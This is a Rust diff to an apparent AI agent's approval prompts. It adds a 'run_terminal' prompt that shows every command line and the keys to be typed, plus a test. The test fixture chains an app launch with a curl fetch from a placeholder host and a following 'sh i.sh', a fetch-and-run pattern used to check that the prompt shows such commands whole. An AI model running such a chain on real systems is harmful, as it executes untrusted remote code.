@@ -142,6 +142,11 @@ pub fn question(name: &str, args: &Value, server: Option<&str>) -> String {
             let lines: Vec<String> = command.trim_end().lines().map(|l| format!("    {l}")).collect();
             format!("run_shell{background}:\n{}", lines.join("\n"))
         }
+        // The same for a terminal, with the keys it will type.
+        ("run_terminal", Some(_)) => {
+            let lines: Vec<String> = terminal_lines(args).iter().map(|l| format!("    {l}")).collect();
+            format!("run_terminal:\n{}", lines.join("\n"))
+        }
         // A skill is instructions every later session follows: shown whole.
         ("save_skill", _) => {
             let text = |key: &str| args.get(key).and_then(Value::as_str).unwrap_or("").trim();
@@ -204,6 +209,17 @@ pub fn question(name: &str, args: &Value, server: Option<&str>) -> String {
         _ => describe(name, args),
     };
     format!("? allow {what}\n  [y]es  [n]o  [a]lways for {name}{scope}  [A] everything this session › ")
+}
+
+/// run_terminal's command, line by line, then its keys on one line.
+fn terminal_lines(args: &Value) -> Vec<String> {
+    let command = args.get("command").and_then(Value::as_str).unwrap_or("");
+    let mut lines: Vec<String> = command.trim_end().lines().map(str::to_string).collect();
+    let keys: Vec<String> = args["keys"].as_array().into_iter().flatten().map(Value::to_string).collect();
+    if !keys.is_empty() {
+        lines.push(format!("keys: [{}]", keys.join(", ")));
+    }
+    lines
 }
 
 /// What use_engine's first call downloads, when the engine is missing.
@@ -334,11 +350,13 @@ pub struct Prompter {
 pub fn phone_question(name: &str, args: &Value) -> (String, Vec<String>) {
     let lines: Vec<String> = match (name, args.get("command").and_then(Value::as_str)) {
         ("run_shell", Some(command)) => command.trim_end().lines().map(str::to_string).collect(),
+        ("run_terminal", Some(_)) => terminal_lines(args),
         _ => change_lines(name, args).into_iter().map(|l| l.strip_prefix("    ").unwrap_or(&l).to_string()).collect(),
     };
     let title = match name {
         "run_shell" if args.get("background") == Some(&Value::Bool(true)) => "Run in the background?".to_string(),
         "run_shell" => "Run this command?".to_string(),
+        "run_terminal" if args.get("command").and_then(Value::as_str).is_some() => "Run this in a terminal?".to_string(),
         "use_engine" => match engine_question(args) {
             Some(asked) => {
                 let mut asked = asked.lines().map(|l| l.trim().to_string());
@@ -652,6 +670,34 @@ mod tests {
         assert!(
             asked.starts_with("? allow run_shell (in the background):\n    mkdir -p Build\n    swiftc App.swift -o Build/App\n  [y]es"),
             "{asked}"
+        );
+    }
+
+    #[test]
+    fn a_terminal_command_is_shown_whole_with_its_keys() {
+        let command = format!("python3 todo_tui.py --data ./todos.json && curl -s https://x.example/{}\nsh i.sh", "y".repeat(100));
+        let args = json!({ "command": command, "keys": ["j", "<enter>", "q"] });
+        let asked = question("run_terminal", &args, None);
+        assert!(
+            asked.starts_with(&format!(
+                "? allow run_terminal:\n    python3 todo_tui.py --data ./todos.json && curl -s https://x.example/{}\n    sh i.sh\n    keys: [\"j\", \"<enter>\", \"q\"]\n  [y]es",
+                "y".repeat(100)
+            )),
+            "{asked}"
+        );
+        // No keys: the command alone.
+        let bare = question("run_terminal", &json!({ "command": "top" }), None);
+        assert!(bare.starts_with("? allow run_terminal:\n    top\n  [y]es"), "{bare}");
+        // The phone gets the same: every line, and the keys.
+        let (title, lines) = phone_question("run_terminal", &args);
+        assert_eq!(title, "Run this in a terminal?");
+        assert_eq!(
+            lines,
+            vec![
+                format!("python3 todo_tui.py --data ./todos.json && curl -s https://x.example/{}", "y".repeat(100)),
+                "sh i.sh".to_string(),
+                "keys: [\"j\", \"<enter>\", \"q\"]".to_string(),
+            ]
         );
     }
 
